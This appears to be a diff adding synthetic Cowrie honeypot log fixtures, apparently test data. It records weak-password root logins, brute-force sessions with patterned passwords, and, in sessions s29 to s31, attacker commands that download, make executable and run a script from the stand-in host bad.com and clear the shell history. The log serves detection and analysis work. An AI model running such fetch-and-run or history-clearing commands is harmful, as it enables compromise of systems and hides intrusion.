@@ -1,0 +1,439 @@
+{"eventid": "cowrie.session.connect", "session": "s1", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s1", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s1", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s1", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s1", "duration": 43.17833199734933}
+{"eventid": "cowrie.session.connect", "session": "s2", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s2", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s2", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s2", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s2", "duration": 30.129731017869346}
+{"eventid": "cowrie.session.connect", "session": "s3", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s3", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s3", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s3", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s3", "duration": 43.51175243599019}
+{"eventid": "cowrie.session.connect", "session": "s4", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s4", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s4", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s4", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s4", "duration": 11.815086546584844}
+{"eventid": "cowrie.session.connect", "session": "s5", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s5", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s5", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s5", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s5", "duration": 31.587539056965742}
+{"eventid": "cowrie.session.connect", "session": "s6", "src_ip": "21.88.105.86"}
+{"eventid": "cowrie.login.success", "session": "s6", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s6", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s6", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s6", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s6", "duration": 36.276283632618245}
+{"eventid": "cowrie.session.connect", "session": "s7", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s7", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s7", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s7", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s7", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s7", "duration": 41.43261693799011}
+{"eventid": "cowrie.session.connect", "session": "s8", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s8", "username": "root", "password": "password"}
+{"eventid": "cowrie.session.closed", "session": "s8", "duration": 42.005730242929744}
+{"eventid": "cowrie.session.connect", "session": "s9", "src_ip": "21.88.105.86"}
+{"eventid": "cowrie.login.success", "session": "s9", "username": "root", "password": "password"}
+{"eventid": "cowrie.session.closed", "session": "s9", "duration": 9.104253219775433}
+{"eventid": "cowrie.session.connect", "session": "s10", "src_ip": "105.209.244.69"}
+{"eventid": "cowrie.login.success", "session": "s10", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s10", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s10", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s10", "duration": 41.194740499495076}
+{"eventid": "cowrie.session.connect", "session": "s11", "src_ip": "21.88.105.86"}
+{"eventid": "cowrie.login.success", "session": "s11", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s11", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s11", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s11", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s11", "duration": 7.603684611277508}
+{"eventid": "cowrie.session.connect", "session": "s12", "src_ip": "21.88.105.86"}
+{"eventid": "cowrie.login.success", "session": "s12", "username": "root", "password": "password"}
+{"eventid": "cowrie.session.closed", "session": "s12", "duration": 44.396779391464335}
+{"eventid": "cowrie.session.connect", "session": "s13", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s13", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s13", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s13", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s13", "duration": 5.470372837684456}
+{"eventid": "cowrie.session.connect", "session": "s14", "src_ip": "105.209.244.69"}
+{"eventid": "cowrie.login.success", "session": "s14", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s14", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s14", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s14", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s14", "duration": 44.57881302919047}
+{"eventid": "cowrie.session.connect", "session": "s15", "src_ip": "105.209.244.69"}
+{"eventid": "cowrie.login.success", "session": "s15", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s15", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s15", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s15", "duration": 28.003977003797917}
+{"eventid": "cowrie.session.connect", "session": "s16", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s16", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s16", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s16", "duration": 32.349356515099565}
+{"eventid": "cowrie.session.connect", "session": "s17", "src_ip": "21.88.105.86"}
+{"eventid": "cowrie.login.success", "session": "s17", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s17", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s17", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s17", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s17", "duration": 13.445417232493181}
+{"eventid": "cowrie.session.connect", "session": "s18", "src_ip": "105.209.244.69"}
+{"eventid": "cowrie.login.success", "session": "s18", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s18", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s18", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s18", "duration": 34.02042665430481}
+{"eventid": "cowrie.session.connect", "session": "s19", "src_ip": "21.88.105.86"}
+{"eventid": "cowrie.login.success", "session": "s19", "username": "root", "password": "password"}
+{"eventid": "cowrie.session.closed", "session": "s19", "duration": 7.843303938758108}
+{"eventid": "cowrie.session.connect", "session": "s20", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s20", "username": "root", "password": "password"}
+{"eventid": "cowrie.session.closed", "session": "s20", "duration": 37.475861134613766}
+{"eventid": "cowrie.session.connect", "session": "s21", "src_ip": "105.209.244.69"}
+{"eventid": "cowrie.login.success", "session": "s21", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s21", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s21", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s21", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s21", "duration": 27.148633686909452}
+{"eventid": "cowrie.session.connect", "session": "s22", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s22", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s22", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s22", "duration": 37.91635394967399}
+{"eventid": "cowrie.session.connect", "session": "s23", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s23", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s23", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s23", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s23", "duration": 43.4496310357772}
+{"eventid": "cowrie.session.connect", "session": "s24", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s24", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s24", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s24", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s24", "duration": 15.783116399159747}
+{"eventid": "cowrie.session.connect", "session": "s25", "src_ip": "249.92.8.183"}
+{"eventid": "cowrie.login.success", "session": "s25", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s25", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s25", "input": "uname -a"}
+{"eventid": "cowrie.command.input", "session": "s25", "input": "uname -a"}
+{"eventid": "cowrie.session.closed", "session": "s25", "duration": 41.02944030482057}
+{"eventid": "cowrie.session.connect", "session": "s26", "src_ip": "151.94.225.150"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass0"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass1"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass2"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass3"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass4"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass5"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass6"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass7"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass8"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass9"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass10"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass11"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass12"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass13"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass14"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass15"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass16"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass17"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass18"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass19"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass20"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass21"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass22"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass23"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass24"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass25"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass26"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass27"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass28"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass29"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass30"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass31"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass32"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass33"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass34"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass35"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass36"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass37"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass38"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass39"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass40"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass41"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass42"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass43"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass44"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass45"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass46"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass47"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass48"}
+{"eventid": "cowrie.login.failed", "session": "s26", "username": "admin", "password": "pass49"}
+{"eventid": "cowrie.session.closed", "session": "s26", "duration": 99.94958989964685}
+{"eventid": "cowrie.session.connect", "session": "s27", "src_ip": "166.169.227.122"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass0"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass1"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass2"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass3"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass4"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass5"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass6"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass7"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass8"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass9"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass10"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass11"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass12"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass13"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass14"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass15"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass16"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass17"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass18"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass19"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass20"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass21"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass22"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass23"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass24"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass25"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass26"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass27"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass28"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass29"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass30"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass31"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass32"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass33"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass34"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass35"}
+{"eventid": "cowrie.login.failed", "session": "s27", "username": "admin", "password": "pass36"}
+{"eventid": "cowrie.session.closed", "session": "s27", "duration": 62.73348338607876}
+{"eventid": "cowrie.session.connect", "session": "s28", "src_ip": "140.150.150.126"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass0"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass1"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass2"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass3"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass4"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass5"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass6"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass7"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass8"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass9"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass10"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass11"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass12"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass13"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass14"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass15"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass16"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass17"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass18"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass19"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass20"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass21"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass22"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass23"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass24"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass25"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass26"}
+{"eventid": "cowrie.login.failed", "session": "s28", "username": "admin", "password": "pass27"}
+{"eventid": "cowrie.session.closed", "session": "s28", "duration": 48.68142697275181}
+{"eventid": "cowrie.session.connect", "session": "s29", "src_ip": "241.204.101.196"}
+{"eventid": "cowrie.login.success", "session": "s29", "username": "user", "password": "user"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s29", "input": "id"}
+{"eventid": "cowrie.session.closed", "session": "s29", "duration": 1900.2905258780372}
+{"eventid": "cowrie.session.connect", "session": "s30", "src_ip": "110.77.124.220"}
+{"eventid": "cowrie.login.success", "session": "s30", "username": "user", "password": "user"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s30", "input": "id"}
+{"eventid": "cowrie.session.closed", "session": "s30", "duration": 1863.2374228591473}
+{"eventid": "cowrie.session.connect", "session": "s31", "src_ip": "231.183.10.24"}
+{"eventid": "cowrie.login.success", "session": "s31", "username": "user", "password": "user"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
